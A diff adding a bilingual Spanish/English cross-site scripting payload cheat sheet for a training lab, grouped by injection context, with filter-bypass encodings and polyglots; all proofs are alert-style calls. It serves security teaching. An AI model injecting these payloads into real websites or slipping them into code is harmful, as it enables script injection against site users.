@@ -1,0 +1,452 @@
+# XSS Lab · chuleta de payloads (v1.2). Texto y ejemplos propios, escritos para este laboratorio.
+# Formato: grupo|contexto[,contexto…][!] ::: payload ::: nota ES ::: nota EN
+#   «!» tras el contexto = ejemplo negativo (en ese contexto NO se ejecuta; está para que veas la diferencia).
+# Todo se prueba en la caja de arena: solo alert, print, confirm, prompt o solved(). Nada de red, cookies ni datos.
+# La lista del curso (payload-box/xss-payload-list) no se copia: se enlaza como fuente de ideas.
+
+# ---------- html · etiquetas que ejecutan en el cuerpo ----------
+html|html ::: <script>alert(1)</script> ::: El bloque clásico. Con innerHTML no se ejecuta, pero sí en una respuesta del servidor o con document.write. ::: The classic block. It does not run through innerHTML, but it does in a server response or with document.write.
+html|html ::: <img src=x onerror=alert(1)> ::: La imagen que falla y llama a onerror. Sirve en casi cualquier inserción de HTML, también por innerHTML. ::: The image that fails and calls onerror. Works in almost any HTML insertion, innerHTML included.
+html|html ::: <svg onload=alert(1)> ::: SVG en línea: load se dispara en cuanto el analizador crea el elemento. ::: Inline SVG: load fires as soon as the parser creates the element.
+html|html ::: <svg/onload=alert(1)> ::: Igual, con una barra en lugar del espacio entre etiqueta y atributo. ::: Same, with a slash instead of the space between tag and attribute.
+html|html ::: <body onload=alert(1)> ::: El body añade sus atributos al body existente; load salta al terminar de cargar. ::: A body tag merges its attributes into the existing body; load fires when loading ends.
+html|html ::: <iframe onload=alert(1)> ::: Un marco vacío dispara load enseguida. ::: An empty frame fires load straight away.
+html|html ::: <details open ontoggle=alert(1)> ::: Con open, el elemento ya está desplegado y ontoggle se dispara solo. ::: With open, the element is already expanded and ontoggle fires by itself.
+html|html ::: <input autofocus onfocus=alert(1)> ::: autofocus enfoca el campo al cargar: nadie tiene que hacer nada. ::: autofocus focuses the field on load: nobody has to do anything.
+html|html ::: <select autofocus onfocus=alert(1)> ::: Mismo truco con un desplegable. ::: Same trick with a dropdown.
+html|html ::: <textarea autofocus onfocus=alert(1)> ::: Mismo truco con un área de texto. ::: Same trick with a textarea.
+html|html ::: <video src=x onerror=alert(1)> ::: Un vídeo con origen inválido lanza error. ::: A video with an invalid source raises error.
+html|html ::: <audio src=x onerror=alert(1)> ::: Lo mismo con audio. ::: The same with audio.
+html|html ::: <video><source onerror=alert(1)></video> ::: El error lo lanza la etiqueta source hija. ::: The error is raised by the child source tag.
+html|html ::: <object data=x onerror=alert(1)> ::: object que no puede cargar su recurso. ::: An object that cannot load its resource.
+html|html ::: <link rel=stylesheet href=x onerror=alert(1)> ::: Una hoja de estilos que no carga lanza error. ::: A stylesheet that fails to load raises error.
+html|html ::: <style onload=alert(1)></style> ::: Los style en línea también disparan load. ::: Inline style elements fire load too.
+html|html ::: <input type=image src=x onerror=alert(1)> ::: El botón de imagen es una imagen: si falla, onerror. ::: The image button is an image: if it fails, onerror.
+html|html ::: <img src=x onerror=print()> ::: Misma imagen con print(): otra función de prueba aceptada. ::: Same image with print(): another accepted proof function.
+html|html ::: <img src=x onerror=confirm(1)> ::: Con confirm(1). ::: With confirm(1).
+html|html ::: <img src=x onerror=prompt(1)> ::: Con prompt(1). ::: With prompt(1).
+html|html ::: <img src=x onerror=solved()> ::: En este laboratorio, solved() también cuenta como prueba. ::: In this lab, solved() also counts as proof.
+html|html ::: <a href=javascript:alert(1)>pulsa</a> ::: Enlace con esquema javascript:; ejecuta al pulsarlo. ::: Link with a javascript: scheme; runs when clicked.
+html|html ::: <button onclick=alert(1)>pulsa</button> ::: Manejador de clic en un botón. ::: Click handler on a button.
+html|html ::: <div onmouseover=alert(1)>pasa por aquí</div> ::: Se dispara al pasar el ratón por encima. ::: Fires when the mouse moves over it.
+html|html ::: <script src=data:,alert(1)></script> ::: Script con origen data: (solo funciona si la política lo permite). ::: Script with a data: source (only works if the policy allows it).
+
+# ---------- events · eventos que se disparan solos ----------
+events|html ::: <body onpageshow=alert(1)> ::: pageshow salta al mostrar la página, sin interacción. ::: pageshow fires when the page is shown, no interaction.
+events|html ::: <img src=data:image/gif;base64,R0lGODlhAQABAAAAACH5BAEKAAEALAAAAAABAAEAAAICTAEAOw== onload=alert(1)> ::: Imagen válida de 1 píxel: aquí es load, no error, el que salta. ::: A valid 1-pixel image: here load, not error, is what fires.
+events|html ::: <input autofocus onfocusin=alert(1)> ::: focusin burbujea y casi nunca está en las listas negras. ::: focusin bubbles and is rarely on blocklists.
+events|html ::: <div tabindex=0 autofocus onfocus=alert(1)>x</div> ::: Cualquier elemento con tabindex puede recibir el foco. ::: Any element with tabindex can receive focus.
+events|html ::: <a href=# autofocus onfocus=alert(1)>x</a> ::: Un enlace con autofocus. ::: A link with autofocus.
+events|html ::: <button autofocus onfocus=alert(1)>x</button> ::: Un botón con autofocus. ::: A button with autofocus.
+events|html ::: <details ontoggle=alert(1) open><summary>x</summary></details> ::: Orden distinto de atributos, mismo efecto. ::: Different attribute order, same effect.
+events|html ::: <svg><animate onbegin=alert(1) attributeName=x dur=1s></svg> ::: La animación SMIL arranca sola y dispara onbegin. ::: The SMIL animation starts on its own and fires onbegin.
+events|html ::: <svg><set onbegin=alert(1) attributeName=x to=0></svg> ::: set es la animación más corta. ::: set is the shortest animation.
+events|html ::: <svg><animatetransform onbegin=alert(1) attributeName=transform></svg> ::: Otra etiqueta de animación con el mismo evento. ::: Another animation tag with the same event.
+events|html ::: <video onloadstart=alert(1) src=x></video> ::: loadstart se dispara al empezar a cargar el medio. ::: loadstart fires when the media starts loading.
+events|html ::: <audio onloadstart=alert(1) src=x></audio> ::: Lo mismo con audio. ::: The same with audio.
+events|html ::: <iframe onload=alert(1) src=about:blank></iframe> ::: about:blank carga al instante. ::: about:blank loads instantly.
+events|html ::: <svg><image href=x onerror=alert(1)></svg> ::: La imagen SVG que falla. ::: The SVG image that fails.
+events|html ::: <link rel=preload as=image href=x onerror=alert(1)> ::: Una precarga que falla. ::: A preload that fails.
+events|html ::: <script onerror=alert(1) src=x></script> ::: Un script externo que no carga dispara onerror en su propia etiqueta. ::: An external script that fails to load fires onerror on its own tag.
+events|html ::: <p style="content-visibility:auto" oncontentvisibilityautostatechange=alert(1)>x</p> ::: Evento moderno de Chrome: salta al cambiar la visibilidad automática. ::: Modern Chrome event: fires when automatic visibility changes.
+events|html ::: <button popovertarget=p>x</button><div popover id=p onbeforetoggle=alert(1)></div> ::: popover: pulsar el botón abre el panel y salta onbeforetoggle. ::: popover: pressing the button opens the panel and onbeforetoggle fires.
+events|html ::: <div popover=manual id=q ontoggle=alert(1)></div><button popovertarget=q>x</button> ::: ontoggle en un popover manual. ::: ontoggle on a manual popover.
+events|html ::: <input type=image src=x onerror=alert(1)> ::: Botón de imagen con origen roto. ::: Image button with a broken source.
+events|html ::: <img src=x onerror=alert(1) onload=alert(2)> ::: Con dos manejadores, si falla el primero queda el segundo. ::: With two handlers, if the first fails the other remains.
+events|html ::: <img src="" onerror=alert(1)> ::: Un src vacío también dispara error. ::: An empty src fires error too.
+events|html ::: <img src=data:, onerror=alert(1)> ::: data: sin contenido: imagen inválida. ::: data: with no content: an invalid image.
+events|html ::: <img srcset=x onerror=alert(1)> ::: srcset en lugar de src. ::: srcset instead of src.
+events|html ::: <picture><source srcset=x><img src=y onerror=alert(1)></picture> ::: El img dentro de picture falla igual. ::: The img inside picture fails just the same.
+events|html ::: <img src=x onerror=alert(1) loading=eager> ::: loading=eager fuerza la carga inmediata. ::: loading=eager forces immediate loading.
+
+# ---------- inter · eventos que esperan una interacción ----------
+inter|html ::: <div onclick=alert(1)>pulsa</div> ::: Clic en cualquier elemento. ::: Click on any element.
+inter|html ::: <div ondblclick=alert(1)>doble clic</div> ::: Doble clic. ::: Double click.
+inter|html ::: <div onmousedown=alert(1)>pulsa</div> ::: Al pulsar el botón del ratón. ::: When the mouse button goes down.
+inter|html ::: <div onmouseup=alert(1)>suelta</div> ::: Al soltar el botón. ::: When the mouse button is released.
+inter|html ::: <div onmouseover=alert(1)>encima</div> ::: Entrar con el ratón (burbujea). ::: Mouse enters (bubbles).
+inter|html ::: <div onmouseenter=alert(1)>encima</div> ::: Entrar con el ratón (no burbujea). ::: Mouse enters (does not bubble).
+inter|html ::: <div onmouseleave=alert(1)>fuera</div> ::: Salir con el ratón. ::: Mouse leaves.
+inter|html ::: <div onmouseout=alert(1)>fuera</div> ::: Salir con el ratón (burbujea). ::: Mouse leaves (bubbles).
+inter|html ::: <div onmousemove=alert(1)>mueve</div> ::: Cualquier movimiento sobre el elemento. ::: Any movement over the element.
+inter|html ::: <div oncontextmenu=alert(1)>botón derecho</div> ::: Menú contextual (botón derecho). ::: Context menu (right click).
+inter|html ::: <div onauxclick=alert(1)>botón central</div> ::: Clic con un botón que no es el principal. ::: Click with a non-primary button.
+inter|html ::: <div onwheel=alert(1)>rueda</div> ::: Rueda del ratón. ::: Mouse wheel.
+inter|html ::: <div onpointerdown=alert(1)>toca</div> ::: Puntero (ratón, lápiz o dedo) pulsa. ::: Pointer (mouse, pen or finger) goes down.
+inter|html ::: <div onpointerup=alert(1)>suelta</div> ::: El puntero se levanta. ::: The pointer is released.
+inter|html ::: <div onpointerover=alert(1)>encima</div> ::: El puntero entra (burbujea). ::: The pointer enters (bubbles).
+inter|html ::: <div onpointerenter=alert(1)>encima</div> ::: El puntero entra (no burbujea). ::: The pointer enters (does not bubble).
+inter|html ::: <div onpointermove=alert(1)>mueve</div> ::: El puntero se mueve. ::: The pointer moves.
+inter|html ::: <div ontouchstart=alert(1)>toca</div> ::: Primer contacto táctil. ::: First touch contact.
+inter|html ::: <input onkeydown=alert(1)> ::: Al pulsar una tecla dentro del campo. ::: When a key goes down in the field.
+inter|html ::: <input onkeyup=alert(1)> ::: Al soltar una tecla. ::: When a key is released.
+inter|html ::: <input onkeypress=alert(1)> ::: Al teclear un carácter (obsoleto pero vivo). ::: When a character is typed (obsolete but alive).
+inter|html ::: <input oninput=alert(1)> ::: Cada vez que cambia el texto. ::: Each time the text changes.
+inter|html ::: <input onchange=alert(1)> ::: Al confirmar un cambio. ::: When a change is committed.
+inter|html ::: <input onselect=alert(1) value=texto> ::: Al seleccionar texto dentro del campo. ::: When text inside the field is selected.
+inter|html ::: <input onpaste=alert(1)> ::: Al pegar. ::: On paste.
+inter|html ::: <input oncopy=alert(1) value=texto> ::: Al copiar. ::: On copy.
+inter|html ::: <input oncut=alert(1) value=texto> ::: Al cortar. ::: On cut.
+inter|html ::: <input oninvalid=alert(1) required> ::: Al validar un campo requerido vacío. ::: When validating an empty required field.
+inter|html ::: <form onsubmit=alert(1)><button>enviar</button></form> ::: Al enviar el formulario. ::: When the form is submitted.
+inter|html ::: <form onreset=alert(1)><button type=reset>borrar</button></form> ::: Al restablecer el formulario. ::: When the form is reset.
+inter|html ::: <div draggable=true ondragstart=alert(1)>arrastra</div> ::: Al empezar a arrastrar. ::: When a drag starts.
+inter|html ::: <div ondragover=alert(1)>suelta aquí</div> ::: Al arrastrar algo por encima. ::: When something is dragged over it.
+inter|html ::: <div ondrop=alert(1)>suelta aquí</div> ::: Al soltar algo encima. ::: When something is dropped on it.
+inter|html ::: <div style="overflow:auto;height:20px" onscroll=alert(1)><br><br><br><br>x</div> ::: Al desplazar el contenido. ::: When the content is scrolled.
+inter|html ::: <div onfocusout=alert(1) tabindex=0>x</div> ::: Al perder el foco (burbujea). ::: When focus is lost (bubbles).
+inter|html ::: <input onblur=alert(1) autofocus> ::: Al perder el foco el campo. ::: When the field loses focus.
+
+# ---------- rcdata · salir de textarea, title, style y comentarios ----------
+rcdata|textarea ::: </textarea><script>alert(1)</script> ::: Dentro de textarea todo es texto: cierra la etiqueta y vuelves al HTML normal. ::: Inside a textarea everything is text: close the tag and you are back in normal HTML.
+rcdata|textarea ::: </textarea><img src=x onerror=alert(1)> ::: Cierre y imagen. ::: Close, then an image.
+rcdata|textarea ::: </textarea><svg onload=alert(1)> ::: Cierre y SVG. ::: Close, then SVG.
+rcdata|textarea ::: </TEXTAREA><svg/onload=alert(1)> ::: El cierre no distingue mayúsculas. ::: The closing tag is case-insensitive.
+rcdata|textarea ::: </textarea ><svg onload=alert(1)> ::: Espacio antes de > en la etiqueta de cierre. ::: A space before > in the closing tag.
+rcdata|textarea ::: </textarea/><svg onload=alert(1)> ::: Barra antes de >, también válido. ::: A slash before >, also valid.
+rcdata|title ::: </title><script>alert(1)</script> ::: title es RCDATA igual que textarea. ::: title is RCDATA just like textarea.
+rcdata|title ::: </title><svg onload=alert(1)> ::: Cierre de title y SVG. ::: Close title, then SVG.
+rcdata|title ::: </title><img src=x onerror=alert(1)> ::: Cierre de title e imagen. ::: Close title, then an image.
+rcdata|style ::: </style><script>alert(1)</script> ::: style es RAWTEXT: solo lo cierra su propia etiqueta. ::: style is RAWTEXT: only its own tag closes it.
+rcdata|style ::: </style><svg onload=alert(1)> ::: Cierre de style y SVG. ::: Close style, then SVG.
+rcdata|xmp ::: </xmp><svg onload=alert(1)> ::: xmp (obsoleto) también es RAWTEXT. ::: xmp (obsolete) is RAWTEXT too.
+rcdata|noscript ::: </noscript><svg onload=alert(1)> ::: Con scripts activos, noscript guarda su contenido como texto. ::: With scripts enabled, noscript keeps its content as text.
+rcdata|iframe ::: </iframe><svg onload=alert(1)> ::: El contenido de un iframe en HTML es texto en bruto. ::: The content of an iframe in HTML is raw text.
+rcdata|template ::: </template><svg onload=alert(1)> ::: template guarda su contenido inerte hasta que se cierra. ::: template keeps its content inert until it is closed.
+rcdata|cmt ::: --><script>alert(1)</script> ::: Cerrar el comentario con --> y seguir en HTML. ::: Close the comment with --> and carry on in HTML.
+rcdata|cmt ::: --><img src=x onerror=alert(1)> ::: Cierre de comentario e imagen. ::: Close the comment, then an image.
+rcdata|cmt ::: --!><svg onload=alert(1)> ::: --!> también cierra un comentario en el analizador HTML. ::: --!> also closes a comment in the HTML parser.
+rcdata|cmt ::: --><svg onload=alert(1)> ::: Cierre de comentario y SVG. ::: Close the comment, then SVG.
+
+# ---------- attr · atributos entre comillas ----------
+attr|dq ::: " onfocus=alert(1) autofocus x=" ::: Cierra las comillas dobles y añade tus atributos; la x final se come la comilla sobrante. ::: Close the double quotes and add your attributes; the trailing x eats the leftover quote.
+attr|dq ::: " autofocus onfocus=alert(1) x=" ::: Mismo orden invertido. ::: Same, order swapped.
+attr|dq ::: "onfocus="alert(1)"autofocus=" ::: Sin espacios: tras un valor entre comillas no hace falta separador. ::: No spaces: after a quoted value no separator is needed.
+attr|dq ::: " onmouseover=alert(1) x=" ::: Para etiquetas que no reciben el foco: el ratón. ::: For tags that cannot take focus: the mouse.
+attr|dq ::: " onpointerover=alert(1) x=" ::: Evento de puntero, menos vigilado. ::: Pointer event, less watched.
+attr|dq ::: " autofocus onfocusin=alert(1) x=" ::: focusin en lugar de focus. ::: focusin instead of focus.
+attr|dq ::: " type=image src=x onerror=alert(1) x=" ::: Convierte un input en imagen rota. ::: Turns an input into a broken image.
+attr|dq ::: "><img src=x onerror=alert(1)> ::: Cierre y nueva imagen. ::: Close, then a new image.
+attr|dq ::: "><svg onload=alert(1)> ::: Cierra comillas y etiqueta, y abre otra nueva. ::: Close the quotes and the tag, and open a new one.
+attr|dq ::: "><script>alert(1)</script> ::: Cierre y script. ::: Close, then a script.
+attr|dq ::: "><details open ontoggle=alert(1)> ::: Cierre y details. ::: Close, then details.
+attr|dq ::: "><body onload=alert(1)> ::: Cierre y body. ::: Close, then body.
+attr|dq ::: "/><svg/onload=alert(1)> ::: Cierre con /> y SVG sin espacios. ::: Close with /> and a spaceless SVG.
+attr|dq ::: " onfocus="alert(1)" autofocus=" ::: Entrecomillado completo del nuevo atributo. ::: Fully quoted new attribute.
+attr|sq ::: ' onfocus=alert(1) autofocus x=' ::: Lo mismo con comillas simples. ::: The same with single quotes.
+attr|sq ::: 'onmouseover='alert(1) ::: Sin espacios y con la última comilla de la página. ::: No spaces, using the page's own last quote.
+attr|sq ::: ' onpointerover=alert(1) x=' ::: Evento de puntero. ::: Pointer event.
+attr|sq ::: ' type=image src=x onerror=alert(1) x=' ::: Input convertido en imagen rota. ::: Input turned into a broken image.
+attr|sq ::: '><img src=x onerror=alert(1)> ::: Cierre e imagen. ::: Close, then an image.
+attr|sq ::: '><svg onload=alert(1)> ::: Cierra y abre etiqueta nueva. ::: Close and open a new tag.
+attr|sq ::: '><script>alert(1)</script> ::: Cierre y script. ::: Close, then a script.
+attr|sq ::: ' autofocus onfocusin=alert(1) x=' ::: focusin con comillas simples. ::: focusin with single quotes.
+attr|sqnodq ::: ' onfocus=alert(1) autofocus x=' ::: Si el servidor solo codifica comillas dobles, el atributo con simples sigue abierto. ::: If the server only encodes double quotes, a single-quoted attribute stays open.
+attr|sqnodq ::: ' onmouseover=alert(1) x=' ::: Lo mismo con el ratón. ::: The same with the mouse.
+attr|dqangles ::: " onfocus=alert(1) autofocus x=" ::: Si solo se codifican < y >, no hace falta ninguna etiqueta nueva. ::: If only < and > are encoded, no new tag is needed.
+attr|dqangles ::: " onmouseover=alert(1) x=" ::: Lo mismo con el ratón. ::: The same with the mouse.
+attr|dqangles ::: " autofocus onfocusin=alert(1) x=" ::: Con focusin. ::: With focusin.
+
+# ---------- unq · atributos sin comillas ----------
+unq|unq ::: x onfocus=alert(1) autofocus ::: Sin comillas, el valor acaba en cualquier espacio: añade tus atributos. ::: Without quotes the value ends at any space: add your attributes.
+unq|unq ::: x onmouseover=alert(1) ::: Con el ratón. ::: With the mouse.
+unq|unq ::: x onpointerover=alert(1) ::: Con el puntero. ::: With the pointer.
+unq|unq ::: x onfocusin=alert(1) autofocus ::: Con focusin. ::: With focusin.
+unq|unq ::: x type=image src=x onerror=alert(1) ::: Input convertido en imagen rota. ::: Input turned into a broken image.
+unq|unq ::: x autofocus onfocus=alert(1) tabindex=0 ::: Con tabindex por si la etiqueta no es enfocable. ::: With tabindex in case the tag is not focusable.
+unq|unq ::: x><svg/onload=alert(1)> ::: Sin espacios: el > termina el valor y la etiqueta. ::: No spaces: the > ends the value and the tag.
+unq|unq ::: x><img src=x onerror=alert(1)> ::: Cierre e imagen. ::: Close, then an image.
+unq|unq ::: x><script>alert(1)</script> ::: Cierre y script. ::: Close, then a script.
+unq|unq ::: x><details open ontoggle=alert(1)> ::: Cierre y details. ::: Close, then details.
+unq|unq ::: x><body onload=alert(1)> ::: Cierre y body. ::: Close, then body.
+unq|unqangles ::: x onfocus=alert(1) autofocus ::: Con < y > codificados no puedes abrir etiquetas, pero los atributos nuevos sí. ::: With < and > encoded you cannot open tags, but new attributes work.
+unq|unqangles ::: x onmouseover=alert(1) ::: Lo mismo con el ratón. ::: The same with the mouse.
+
+# ---------- url · href, src y esquemas ----------
+url|url ::: javascript:alert(1) ::: El esquema javascript: ejecuta código al pulsar el enlace. ::: The javascript: scheme runs code when the link is clicked.
+url|url ::: JaVaScRiPt:alert(1) ::: El esquema no distingue mayúsculas. ::: The scheme is case-insensitive.
+url|url ::: javascript:alert(1)// ::: Con // al final se comenta cualquier resto que añada la página. ::: A trailing // comments out anything the page appends.
+url|url ::: javascript:void(alert(1)) ::: void evita que el resultado reemplace la página. ::: void keeps the result from replacing the page.
+url|url ::: javascript:print() ::: Con print(). ::: With print().
+url|url ::: javascript:confirm(1) ::: Con confirm(1). ::: With confirm(1).
+url|url ::: javascript:prompt(1) ::: Con prompt(1). ::: With prompt(1).
+url|url ::: javascript:solved() ::: Con solved(), la prueba propia del laboratorio. ::: With solved(), the lab's own proof.
+url|url ::: javascript:alert(document.domain) ::: La prueba que se suele enseñar para demostrar el origen afectado. ::: The proof usually shown to demonstrate the affected origin.
+url|url ::: javascript&colon;alert(1) ::: &colon; es la entidad con nombre de los dos puntos. ::: &colon; is the named entity for the colon.
+url|url ::: javascript&#58;alert(1) ::: Los dos puntos en decimal. ::: The colon in decimal.
+url|url ::: javascript&#x3a;alert(1) ::: Los dos puntos en hexadecimal. ::: The colon in hexadecimal.
+url|url ::: java&Tab;script:alert(1) ::: El navegador elimina tabuladores y saltos de línea dentro de la URL. ::: The browser strips tabs and newlines inside a URL.
+url|url ::: java&NewLine;script:alert(1) ::: Lo mismo con un salto de línea con nombre. ::: The same with a named newline.
+url|url ::: java&#9;script:alert(1) ::: Tabulador en decimal. ::: Tab in decimal.
+url|url ::: java&#10;script:alert(1) ::: Salto de línea en decimal. ::: Newline in decimal.
+url|url ::: java&#13;script:alert(1) ::: Retorno de carro en decimal. ::: Carriage return in decimal.
+url|url ::: &#106;avascript:alert(1) ::: La j en decimal. ::: The j in decimal.
+url|url ::: &#x6A;avascript:alert(1) ::: La j en hexadecimal. ::: The j in hexadecimal.
+url|url ::: javascript:%61lert(1) ::: Tras el esquema, el código se decodifica como URL. ::: After the scheme, the code is URL-decoded.
+url|url ::: javascript:alert%281%29 ::: Paréntesis codificados. ::: Encoded parentheses.
+url|url ::: javascript:/*x*/alert(1) ::: Comentario en medio del código. ::: A comment in the middle of the code.
+url|url ::: javascript://%0aalert(1) ::: // abre un comentario, pero el salto de línea codificado lo cierra. ::: // opens a comment, but the encoded newline closes it.
+url|url ::: javascript:alert`1` ::: Plantilla etiquetada en lugar de paréntesis. ::: A tagged template instead of parentheses.
+url|scriptsrc ::: data:,alert(1) ::: En un src de script, data: lleva el código dentro de la propia URL. ::: In a script src, data: carries the code inside the URL itself.
+url|scriptsrc ::: data:text/javascript,alert(1) ::: Con el tipo MIME completo. ::: With the full MIME type.
+url|scriptsrc ::: data:;base64,YWxlcnQoMSk= ::: El mismo código en base64. ::: The same code in base64.
+url|nojsci ::: java&Tab;script:alert(1) ::: Un filtro que busca «javascript:» en el texto sin decodificar no ve el tabulador en forma de entidad. ::: A filter looking for «javascript:» in the raw text does not see the tab as an entity.
+url|nojsci ::: java&#x09;script:alert(1) ::: Tabulador en hexadecimal. ::: Tab in hexadecimal.
+url|nojsci ::: &#x6A;avascript:alert(1) ::: Una letra codificada basta para romper la coincidencia. ::: One encoded letter is enough to break the match.
+url|nojsci ::: javascript&colon;alert(1) ::: Los dos puntos como entidad. ::: The colon as an entity.
+url|nojsonce ::: javajavascript:script:alert(1) ::: El filtro borra una vez y el texto restante vuelve a formar el esquema. ::: The filter removes once and the leftover text forms the scheme again.
+url|nojsonce ::: JAVAjavascript:SCRIPT:alert(1) ::: Lo mismo, con mayúsculas mezcladas. ::: The same, with mixed case.
+
+# ---------- js · cadenas y código JavaScript ----------
+js|jssq ::: ';alert(1)// ::: Cierra la cadena, separa con ; y comenta el resto. ::: Close the string, separate with ; and comment out the rest.
+js|jssq ::: ';alert(1);' ::: Sin comentario: abre otra cadena para consumir la comilla final. ::: No comment: open another string to swallow the final quote.
+js|jssq ::: '-alert(1)-' ::: Operadores en lugar de ; para encajar en la expresión. ::: Operators instead of ; to fit inside the expression.
+js|jssq ::: '+alert(1)+' ::: Con la concatenación. ::: With concatenation.
+js|jssq ::: '*alert(1)*' ::: Con la multiplicación. ::: With multiplication.
+js|jssq ::: ';alert(1)<!-- ::: <!-- también comenta una línea en JavaScript. ::: <!-- also comments a line out in JavaScript.
+js|jssq ::: </script><script>alert(1)</script> ::: Cierra y abre otro script. ::: Close and open another script.
+js|jssq ::: </ScRiPt><img src=x onerror=alert(1)> ::: El cierre admite mayúsculas mezcladas. ::: The closing tag accepts mixed case.
+js|jssq ::: </script><svg onload=alert(1)> ::: El analizador HTML corta el script en </script>, antes de que JavaScript lo lea. ::: The HTML parser ends the script at </script>, before JavaScript reads it.
+js|jssqesc ::: \';alert(1)// ::: Si solo se escapan las comillas, tu barra invertida escapa la barra del servidor. ::: If only quotes are escaped, your backslash escapes the server's backslash.
+js|jssqesc ::: \'-alert(1)// ::: Con operador. ::: With an operator.
+js|jsdq ::: ";alert(1)// ::: Cierra la cadena de comillas dobles. ::: Close the double-quoted string.
+js|jsdq ::: ";alert(1);" ::: Sin comentario. ::: No comment.
+js|jsdq ::: "-alert(1)-" ::: Con operadores. ::: With operators.
+js|jsdq ::: "+alert(1)+" ::: Con concatenación. ::: With concatenation.
+js|jsdq ::: </script><svg onload=alert(1)> ::: Cierre del bloque script. ::: Close the script block.
+js|jsdqesc ::: \";alert(1)// ::: Mismo truco de la barra invertida con comillas dobles. ::: Same backslash trick with double quotes.
+js|jsnum ::: 0;alert(1) ::: Un valor numérico sin comillas: no hay nada que cerrar. ::: An unquoted numeric value: there is nothing to close.
+js|jsnum ::: 1-alert(1) ::: Con una resta: la llamada se evalúa para calcular el valor. ::: With a subtraction: the call is evaluated to compute the value.
+js|jsnum ::: alert(1) ::: A veces basta con escribir la llamada. ::: Sometimes writing the call is enough.
+js|jsarg ::: ');alert(1)// ::: Argumento de una función: cierra la cadena y la llamada. ::: Function argument: close the string and the call.
+js|jsarg ::: '),alert(1),(' ::: Con el operador coma, sin comentar. ::: With the comma operator, no comment.
+js|jsarg ::: '-alert(1)-' ::: Operadores dentro del argumento. ::: Operators inside the argument.
+js|hnd ::: ');alert(1)// ::: En un manejador onclick='f(\'…\')' la codificación HTML no basta: el navegador decodifica las entidades antes de ejecutar. ::: In an onclick='f(\'…\')' handler HTML encoding is not enough: the browser decodes entities before running.
+js|hnd ::: '),alert(1),(' ::: Con coma. ::: With comma.
+js|hnd ::: ')-alert(1)-(' ::: Con operadores. ::: With operators.
+js|jscmt ::: </script><svg onload=alert(1)> ::: Dentro de un comentario // de JavaScript, </script> sigue cerrando el bloque. ::: Inside a // JavaScript comment, </script> still closes the block.
+js|jsblock ::: */alert(1)/* ::: Dentro de /* … */, cierra el comentario con */. ::: Inside /* … */, close the comment with */.
+js|jsblock ::: */alert(1);// ::: Cierra y comenta el resto de la línea. ::: Close, then comment out the rest of the line.
+js|eval ::: ";alert(1);" ::: eval sobre un texto armado a mano: sale de la cadena. ::: eval over a hand-built string: break out of it.
+js|eval ::: "-alert(1)-" ::: Con operadores. ::: With operators.
+js|st ::: ');alert(1)// ::: setTimeout con una cadena es un eval disfrazado. ::: setTimeout with a string is eval in disguise.
+js|st ::: '),alert(1),(' ::: Con comas. ::: With commas.
+js|fn ::: "+alert(1)+" ::: new Function('return "' + dato + '"') compila el texto como código; un return antes impediría «;», pero no la concatenación. ::: new Function('return "' + data + '"') compiles the text as code; an earlier return would defeat «;», but not concatenation.
+js|fn ::: "-alert(1)-" ::: Con operadores. ::: With operators.
+
+# ---------- tpl · plantillas con backticks ----------
+tpl|tpl ::: ${alert(1)} ::: ${…} evalúa una expresión: no hace falta cerrar nada. ::: ${…} evaluates an expression: nothing needs closing.
+tpl|tpl ::: ${print()} ::: Con print(). ::: With print().
+tpl|tpl ::: ${confirm(1)} ::: Con confirm(1). ::: With confirm(1).
+tpl|tpl ::: ${prompt(1)} ::: Con prompt(1). ::: With prompt(1).
+tpl|tpl ::: ${solved()} ::: Con solved(). ::: With solved().
+tpl|tpl ::: `;alert(1);` ::: Cerrar y abrir otra plantilla si se permiten los backticks. ::: Close and open another template if backticks are allowed.
+tpl|tpl ::: `-alert(1)-` ::: Con operadores. ::: With operators.
+tpl|tpl ::: ${[].constructor.constructor('alert(1)')()} ::: Sin nombrar alert: el constructor de Function compila texto. ::: Without naming alert: the Function constructor compiles text.
+tpl|tpl ::: ${window['al'+'ert'](1)} ::: El nombre partido en dos cadenas. ::: The name split in two strings.
+tpl|tpl ::: ${(()=>alert(1))()} ::: Una función flecha que se llama al instante. ::: An arrow function called at once.
+tpl|tpl ::: ${alert`1`} ::: Plantilla etiquetada dentro de la plantilla. ::: A tagged template inside the template.
+tpl|tpl ::: </script><svg onload=alert(1)> ::: Aunque estés en backticks, </script> corta el bloque. ::: Even inside backticks, </script> ends the block.
+
+# ---------- svg · SVG y MathML ----------
+svg|html ::: <svg><script>alert(1)</script></svg> ::: Un script dentro de SVG se ejecuta. ::: A script inside SVG runs.
+svg|html ::: <svg><script>alert&#40;1&#41;</script></svg> ::: Dentro de SVG las entidades se decodifican también en el script. ::: Inside SVG, entities are decoded in the script too.
+svg|html ::: <svg><script href=data:,alert(1) /></svg> ::: El script SVG puede cargar desde href. ::: The SVG script can load from href.
+svg|html ::: <svg><script xlink:href=data:,alert(1) /></svg> ::: Con el espacio de nombres xlink. ::: With the xlink namespace.
+svg|html ::: <svg><a href=javascript:alert(1)><text y=20>pulsa</text></a></svg> ::: Enlace dentro de SVG. ::: A link inside SVG.
+svg|html ::: <svg><circle onmouseover=alert(1) r=50 cx=50 cy=50 /></svg> ::: Manejadores en las formas SVG. ::: Handlers on SVG shapes.
+svg|html ::: <svg><rect width=100 height=100 onclick=alert(1) /></svg> ::: Clic en una forma. ::: Click on a shape.
+svg|html ::: <svg><image href=x onerror=alert(1)></svg> ::: Imagen SVG que falla. ::: A failing SVG image.
+svg|html ::: <math><mi onmouseover=alert(1)>x</mi></math> ::: MathML acepta manejadores de evento globales. ::: MathML accepts global event handlers.
+svg|html ::: <math onclick=alert(1)><mi>x</mi></math> ::: Clic en una fórmula. ::: Click on a formula.
+svg|html ::: <math><a href=javascript:alert(1)>x</a></math> ::: Enlace dentro de MathML. ::: A link inside MathML.
+svg|html ::: <math><mtext><img src=x onerror=alert(1)></mtext></math> ::: Una etiqueta HTML dentro de un punto de integración de MathML. ::: An HTML tag inside a MathML integration point.
+svg|html ::: <svg><foreignObject><img src=x onerror=alert(1)></foreignObject></svg> ::: foreignObject vuelve a HTML dentro del SVG. ::: foreignObject goes back to HTML inside the SVG.
+
+# ---------- poly · políglotas ----------
+poly|html,dq,unq ::: x"><svg/onload=alert(1)// ::: Cierra comillas y etiqueta si hace falta, y sigue válido en el cuerpo. ::: Closes quotes and tag if needed, and stays valid in the body.
+poly|html,dq,sq ::: '"><svg/onload=alert(1)> ::: Sirve en comillas dobles, simples y en el cuerpo. ::: Works in double quotes, single quotes and the body.
